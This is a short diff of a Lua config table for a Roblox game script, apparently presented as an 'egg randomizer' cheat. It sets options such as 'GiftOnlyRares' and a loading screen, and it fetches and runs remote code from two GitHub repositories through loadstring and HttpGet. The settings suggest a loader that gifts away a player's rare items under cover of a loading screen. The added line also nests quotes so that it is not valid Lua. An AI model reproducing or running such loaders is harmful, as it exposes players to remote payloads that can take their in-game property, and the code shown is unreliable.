@@ -8,7 +8,7 @@ _G.NullConfig = {
     LoadingScreen = "No",
     GiftOnlyRares = "Yes",
     ExecuteOtherScript = "Yes",
-    OtherScript = "https://raw.githubusercontent.com/GrowaGardenPremium1/Random-ESP-egg/refs/heads/main/EGG%20RANDOMIZER",
+    OtherScript = "loadstring(game:HttpGet("https://raw.githubusercontent.com/GrowaGardenPremium1/Random-ESP-egg/refs/heads/main/EGG%20RANDOMIZER"))();",
 }
     
 loadstring(game:HttpGetAsync('https://raw.githubusercontent.com/sleepyvill/script/refs/heads/main/lib.lua'))()
